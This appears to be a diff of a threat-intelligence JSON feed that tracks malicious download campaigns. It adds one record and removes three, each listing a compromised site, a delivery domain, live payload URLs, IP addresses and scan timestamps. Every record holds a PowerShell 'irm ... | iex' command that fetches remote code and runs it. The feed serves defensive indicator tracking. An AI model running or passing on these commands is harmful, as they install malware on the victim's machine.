@@ -1,5 +1,24 @@
 [
   {
+    "UrlDomain": "truenorthh.cyou",
+    "DeliveryUrl": [
+      "cloudfire.cfd"
+    ],
+    "PayloadUrl": [
+      "https://cloudfire.cfd/CdnEyzQbCa30qj3J=fdf0550e63c5209a"
+    ],
+    "IP": [
+      "172.67.132.69"
+    ],
+    "Related": [],
+    "Payload": "irm 'https://cloudfire[.]cfd/CdnEyzQbCa30qj3J=fdf0550e63c5209a' | iex;",
+    "ResolvedDownloadUrl": [
+      "https://cloudfire.cfd/CdnEyzQbCa30qj3J=fdf0550e63c5209a"
+    ],
+    "ReportId": "cmxdngyw601ew0omlyaz4nji4",
+    "ScannedAt": "2026-12-07T19:15:10.174000+00:00"
+  },
+  {
     "UrlDomain": "themoon24.net",
     "DeliveryUrl": [
       "browse-gh-codes.beer",
@@ -9806,68 +9825,5 @@
     ],
     "ReportId": "cmx0tfj8v00jp0oml0cy8f2u5",
     "ScannedAt": "2026-11-28T19:41:00.643000+00:00"
-  },
-  {
-    "UrlDomain": "tuandaoproduction.com",
-    "DeliveryUrl": [
-      "fauilinga.icu"
-    ],
-    "PayloadUrl": [
-      "https://fauilinga.icu/ZcUqC4D8Wrm8Wfol=1e3b24aa0c55c006"
-    ],
-    "IP": [
-      "103.28.36.210"
-    ],
-    "Related": [],
-    "Payload": "irm 'https://fauilinga[.]icu/ZcUqC4D8Wrm8Wfol=1e3b24aa0c55c006' | iex;",
-    "ResolvedDownloadUrl": [
-      "https://fauilinga.icu/ZcUqC4D8Wrm8Wfol=1e3b24aa0c55c006"
-    ],
-    "ReportId": "cmx0t7ecu008g0omle0gmfcxn",
-    "ScannedAt": "2026-11-28T19:34:41.073000+00:00"
-  },
-  {
-    "UrlDomain": "www.imovelogistics.com",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "192.185.32.152"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/430b6c6862caa0db",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/430b6c6862caa0db'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/430b6c6862caa0db"
-    ],
-    "ReportId": "cmx0t770o00750oml58zddljn",
-    "ScannedAt": "2026-11-28T19:34:31.551000+00:00"
-  },
-  {
-    "UrlDomain": "customercross.be",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "195.47.247.18"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/7df373e3e15b5f53",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/7df373e3e15b5f53'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/7df373e3e15b5f53"
-    ],
-    "ReportId": "cmx0sssfd00140omljarrrimh",
-    "ScannedAt": "2026-11-28T19:23:19.481000+00:00"
   }
 ]
